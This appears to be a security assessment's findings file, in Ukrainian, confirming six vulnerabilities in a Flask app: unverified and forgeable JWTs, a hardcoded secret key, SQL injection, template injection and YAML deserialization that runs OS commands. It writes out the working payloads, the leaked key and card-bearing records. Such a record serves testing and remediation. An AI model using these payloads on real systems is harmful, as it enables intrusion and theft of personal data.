@@ -1,0 +1,50 @@
+[
+  {
+    "vuln": "V1",
+    "cwe": "CWE-347",
+    "title": "Підпис JWT не перевіряється (обхід автентифікації + IDOR)",
+    "request": "GET /get/2 з токеном, підписаним НЕВІРНИМ ключем 'totally-wrong-key'",
+    "response": "HTTP 200; тіло: {\n  \"cc_num\": \"3088793192304391\", \n  \"email\": \"brittanyhill@hotmail.com\", \n  \"firstname\": \"Kara\", \n  \"id\": 2, \n  \"lastname\": \"Kemp\", \n  \"username\": \"martineznorma\"\n}\n",
+    "verdict": "ПІДТВЕРДЖЕНО: сервер прийняв завідомо недійсний підпис і видав запис клієнта з номером картки"
+  },
+  {
+    "vuln": "V2",
+    "cwe": "CWE-321",
+    "title": "Жорстко закодований ключ підпису JWT -> підробка дійсного токена",
+    "request": "POST /fetch/customer {id:1} з токеном, підписаним ключем 'secret' (без входу й без крадіжки чужого токена)",
+    "response": "HTTP 200; тіло: {\n  \"cc_num\": \"6011759770900640\", \n  \"email\": \"michael55@hotmail.com\", \n  \"firstname\": \"Nathan\", \n  \"id\": 1, \n  \"lastname\": \"Young\", \n  \"username\": \"millerjessica\"\n}\n",
+    "verdict": "ПІДТВЕРДЖЕНО: підроблений токен пройшов перевірку verify_jwt і надав доступ до даних"
+  },
+  {
+    "vuln": "V3",
+    "cwe": "CWE-798",
+    "title": "Жорстко закодований Flask secret_key (підробка сесії)",
+    "request": "Генерація сесійного cookie ключем app.secret_key з вихідного коду",
+    "response": "secret_key з коду: 'F12Zr47j\\x03yX R~X@H!jmM]Lwf/,?KT'",
+    "verdict": "ПІДТВЕРДЖЕНО статично: ключ у відкритому вигляді в коді (No module named 'itsdangerous')"
+  },
+  {
+    "vuln": "V4",
+    "cwe": "CWE-89",
+    "title": "SQL-ін'єкція у пошуку клієнтів",
+    "request": "POST /search {search: \"zzz' OR '1'='1\"} (параметр тавтології)",
+    "response": "HTTP 200; рядків повернуто: 5; приклад: [['Nathan', 'Young', 'millerjessica'], ['Kara', 'Kemp', 'martineznorma']]",
+    "verdict": "ПІДТВЕРДЖЕНО: тавтологія повернула всі записи таблиці customer, хоча збігів за іменем не було"
+  },
+  {
+    "vuln": "V5",
+    "cwe": "CWE-94",
+    "title": "Ін'єкція шаблону (SSTI) в обробнику помилки 404",
+    "request": "GET /zz/{{7*7}} та GET /zz/{{config['SECRET_KEY_HMAC']}}",
+    "response": "перше: вираз {{7*7}} обчислено до '49' у відповіді: так; друге: розкрито конфіг: так",
+    "verdict": "ПІДТВЕРДЖЕНО: серверний шаблонізатор виконав вираз користувача (шлях до віддаленого виконання коду та витоку секретів)"
+  },
+  {
+    "vuln": "V6",
+    "cwe": "CWE-502",
+    "title": "Небезпечна десеріалізація YAML (віддалене виконання коду)",
+    "request": "POST /yaml_hammer з YAML-пейлоадом !!python/object/apply:subprocess.check_output ['echo', MARKER]",
+    "response": "HTTP 200; маркер команди у відповіді: так; тіло: <html>\n<head>\n    <title>Website</title>\n<style>\n@import url(http://fonts.googleapis.com/css?family=Amatic+SC:700);\n \nbody{\n    text-align: center;    \n}\nh1{\n  ",
+    "verdict": "ПІДТВЕРДЖЕНО: yaml.load виконав довільну команду ОС на сервері"
+  }
+]
